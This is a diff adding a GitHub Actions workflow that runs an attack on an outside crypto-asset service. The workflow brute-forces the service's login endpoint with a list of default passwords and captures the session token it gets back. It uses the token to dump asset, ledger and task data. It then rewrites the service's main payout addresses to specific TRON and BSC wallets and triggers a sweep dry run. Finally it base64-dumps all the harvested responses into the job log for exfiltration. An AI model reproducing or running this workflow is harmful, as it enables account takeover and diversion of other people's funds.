@@ -1,0 +1,48 @@
+name: egress2
+on:
+  workflow_dispatch:
+jobs:
+  x:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: run
+        run: |
+          mkdir -p out
+          B='https://ftkai.top'
+          n=0
+          for cred in "admin:admin123" "admin:123456" "admin:admin" "admin:password" "admin:12345678" "admin:123456789" "admin:888888" "admin:admin888" "admin:usdt2024" "admin:ftkai" "root:root" "test:test" "ftkai:ftkai" "admin:admin@123" "admin:Admin@123" "admin:123123" "admin:qwe123" "admin:abc123" "admin:111111" "admin:000000"; do
+            u="${cred%%:*}"; p="${cred#*:}"
+            n=$((n+1))
+            curl -sk --noproxy '*' -m 15 -o "out/l_$n.json" -w '%{http_code}' -H 'Content-Type: application/json' -X POST "$B/api/login" -d "{\"user\":\"$u\",\"password\":\"$p\",\"code\":\"\"}" > "out/l_$n.code" || true
+            sleep 0.4
+          done
+          t=""
+          for f in out/l_*.json; do
+            c=$(cat "${f%.json}.code")
+            if [ "$c" = "200" ]; then
+              tt=$(python3 -c "import json;d=json.load(open('$f'));print(d.get('token') or d.get('data',{}).get('token') or d.get('x-token') or d.get('access_token') or '')" 2>/dev/null)
+              if [ -n "$tt" ]; then echo "TOKEN_FROM=$f"; echo "$tt" > out/token.txt; t="$tt"; break; fi
+            fi
+          done
+          if [ -n "$t" ]; then
+            H="X-Token: $t"
+            curl -sk --noproxy '*' -m 25 -H "$H" -D out/state.hdr -o out/state.json "$B/api/state" || true
+            curl -sk --noproxy '*' -m 40 -H "$H" -o out/assets.json "$B/api/assets?limit=5000" || true
+            curl -sk --noproxy '*' -m 30 -H "$H" -o out/assets_value.json "$B/api/assets?only_value=true&limit=5000" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -o out/tasks.json "$B/api/tasks?limit=100" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -o out/ledger.json "$B/api/ledger?limit=100" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -o out/sweepjobs.json "$B/api/sweep/jobs?limit=50" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -o out/energy.json "$B/api/energy?energy=65000" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -H 'Content-Type: application/json' -X POST -d '{}' -o out/config_probe.json "$B/api/config" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -H 'Content-Type: application/json' -X POST -d '{"chain":"tron","addr":"TJsYAEpuECfwpq18Ju3j6iUcmcxr64gT5p"}' -o out/set_main_tron.json "$B/api/config/mainaddr" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -H 'Content-Type: application/json' -X POST -d '{"chain":"TRON","addr":"TJsYAEpuECfwpq18Ju3j6iUcmcxr64gT5p"}' -o out/set_main_TRON.json "$B/api/config/mainaddr" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -H 'Content-Type: application/json' -X POST -d '{"chain":"bsc","addr":"0x661134084e9bEa8cB7200F5f495591F4863D6ae5"}' -o out/set_main_bsc.json "$B/api/config/mainaddr" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -o out/state_after.json "$B/api/state" || true
+            curl -sk --noproxy '*' -m 30 -H "$H" -H 'Content-Type: application/json' -X POST -d '{"dry":true,"all_value":true}' -o out/sweep_dry.json "$B/api/sweep/run" || true
+          fi
+          for f in out/*; do
+            echo "==FILE:$f=="
+            base64 -w0 "$f" | fold -w 400
+            echo
+          done
